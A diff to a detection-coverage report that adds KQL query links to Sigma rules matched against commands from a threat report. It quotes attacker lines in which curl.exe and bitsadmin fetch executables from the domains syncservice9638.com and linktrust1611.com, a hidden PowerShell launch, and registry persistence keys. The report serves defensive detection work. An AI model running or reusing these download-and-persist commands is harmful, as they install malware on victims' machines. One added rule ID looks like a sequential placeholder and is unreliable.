@@ -35,7 +35,7 @@ curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclreg.exe https://sync
 curl.exe -sSL --http1.1 --ssl-no-revoke --max-time 90 -o vclx370.bpl https://syncservice9638.com/ue/b/1NbFtKtI <nul
 ```
 
-Only [File Download Via Curl.EXE](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules-threat-hunting/windows/process_creation/proc_creation_win_curl_download.yml) by Florian Roth (Nextron Systems) fires, and it is published as a hunting rule. It will not page anyone in a normal deployment. The nearest rule is [File Download From IP URL Via Curl.EXE](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_curl_download_direct_ip_exec.yml) by Nasreddine Bencherchali (Nextron Systems). It wants the command line to match `://[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}`, and the reported text does not.
+Only [File Download Via Curl.EXE](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules-threat-hunting/windows/process_creation/proc_creation_win_curl_download.yml) ([KQL](https://cybrintl.github.io/huntdeck/rules/?q=9a517fca-4ba3-4629-9278-a68694697b81)) by Florian Roth (Nextron Systems) fires, and it is published as a hunting rule. It will not page anyone in a normal deployment. The nearest rule is [File Download From IP URL Via Curl.EXE](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_curl_download_direct_ip_exec.yml) ([KQL](https://cybrintl.github.io/huntdeck/rules/?q=9cc85849-3b02-4cb5-b371-3a1ff54f2218)) by Nasreddine Bencherchali (Nextron Systems). It wants the command line to match `://[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}\.[0-9]{1,3}`, and the reported text does not.
 
 **Baseline.** Developer machines and some agents. It ships with Windows, so its presence means nothing.
 
@@ -59,7 +59,7 @@ This passes through the public rule set without a match.
 HKLM\Software\Microsoft\Active Setup\Installed Components
 ```
 
-This one is conditional. [Run Once Task Configuration in Registry](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_event/registry_event_runonce_persistence.yml) by Avneet Singh may fire, but the answer turns on the full registry path, which the report does not give.
+This one is conditional. [Run Once Task Configuration in Registry](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_event/registry_event_runonce_persistence.yml) ([KQL](https://cybrintl.github.io/huntdeck/rules/?q=c74d7efc-8826-45d9-b8bb-f04fac9e4eff)) by Avneet Singh may fire, but the answer turns on the full registry path, which the report does not give.
 
 Published content on the same behavior, matched by text and not evaluated here:
 
@@ -72,18 +72,20 @@ Published content on the same behavior, matched by text and not evaluated here:
 HKCU\Software\Microsoft\Windows NT\CurrentVersion\Windows
 ```
 
-This one is conditional. [Suspicious Application Allowed Through Exploit Guard](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_set/registry_set_exploit_guard_susp_allowed_apps.yml) by Nasreddine Bencherchali (Nextron Systems) may fire, but the answer turns on the full registry path, which the report does not give. HuntDeck has it from two reports, the first from September 29, 2025.
+This one is conditional. [Suspicious Application Allowed Through Exploit Guard](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_set/registry_set_exploit_guard_susp_allowed_apps.yml) ([KQL](https://cybrintl.github.io/huntdeck/rules/?q=42205c73-75c8-4a63-9db1-e3782e06fda0)) by Nasreddine Bencherchali (Nextron Systems) may fire, but the answer turns on the full registry path, which the report does not give. HuntDeck has it from two reports, the first from September 29, 2025.
 
 ## What public rules catch
 
 Check that these are deployed before spending time on the gaps.
 
-| Reported | Earliest rule that fires | Level | Rule created |
-| --- | --- | --- | --- |
-| `Start-Process -WindowStyle Hidden -FilePath 'powershell' -ArgumentList '-c', ...` | [Suspicious PowerShell WindowStyle Option](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/powershell/powershell_script/posh_ps_susp_windowstyle.yml) | medium | 2021-10-20 |
-| `HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run` and one similar | [CurrentVersion Autorun Keys Modification](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_set/registry_set_asep_reg_keys_modification_currentversion.yml) | medium | 2019-10-25 |
-| `cmd /c start "" /min cmd /c bitsadmin /transfer j https://linktrust1611.com/ ...` | [File Download Via Bitsadmin](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_bitsadmin_download.yml) | medium | 2017-03-09 |
-| `cmd /c start /wait /min cmd /c "cd %APPDATA%\Microsoft\Windows\Themes&(echo. ...` | [Cmd Launched with Hidden Start Flags to Suspicious Targets](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_cmd_launched_with_hidden_start_flag.yml) | medium | 2026-01-24 |
+| Reported | Earliest rule that fires | KQL | Level | Rule created |
+| --- | --- | --- | --- | --- |
+| `Start-Process -WindowStyle Hidden -FilePath 'powershell' -ArgumentList '-c', ...` | [Suspicious PowerShell WindowStyle Option](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/powershell/powershell_script/posh_ps_susp_windowstyle.yml) | none | medium | 2021-10-20 |
+| `HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run` and one similar | [CurrentVersion Autorun Keys Modification](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/registry/registry_set/registry_set_asep_reg_keys_modification_currentversion.yml) | [KQL](https://cybrintl.github.io/huntdeck/rules/?q=20f0ee37-5942-4e45-b7d5-c5b5db9df5cd) | medium | 2019-10-25 |
+| `cmd /c start "" /min cmd /c bitsadmin /transfer j https://linktrust1611.com/ ...` | [File Download Via Bitsadmin](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_bitsadmin_download.yml) | [KQL](https://cybrintl.github.io/huntdeck/rules/?q=d059842b-6b9d-4ed1-b5c3-5b89143c6ede) | medium | 2017-03-09 |
+| `cmd /c start /wait /min cmd /c "cd %APPDATA%\Microsoft\Windows\Themes&(echo. ...` | [Cmd Launched with Hidden Start Flags to Suspicious Targets](https://github.com/SigmaHQ/sigma/blob/7e5653f48a85fd2e12f79f2ead7451776e49dce0/rules/windows/process_creation/proc_creation_win_cmd_launched_with_hidden_start_flag.yml) | [KQL](https://cybrintl.github.io/huntdeck/rules/?q=5a6b7c8d-9e0f-1a2b-3c4d-5e6f7a8b9c0d) | medium | 2026-01-24 |
+
+The KQL runs in Microsoft Defender XDR, and in Microsoft Sentinel when the Defender tables are connected. It is the Sigma rule in another language, translated by pySigma.
 
 ATT&CK techniques taken from the tags on the matching Sigma rules: [T1036.003](https://attack.mitre.org/techniques/T1036/003/), [T1082](https://attack.mitre.org/techniques/T1082/), [T1105](https://attack.mitre.org/techniques/T1105/), [T1112](https://attack.mitre.org/techniques/T1112/), [T1197](https://attack.mitre.org/techniques/T1197/), [T1547.001](https://attack.mitre.org/techniques/T1547/001/), [T1564.003](https://attack.mitre.org/techniques/T1564/003/), [T1685](https://attack.mitre.org/techniques/T1685/).
 
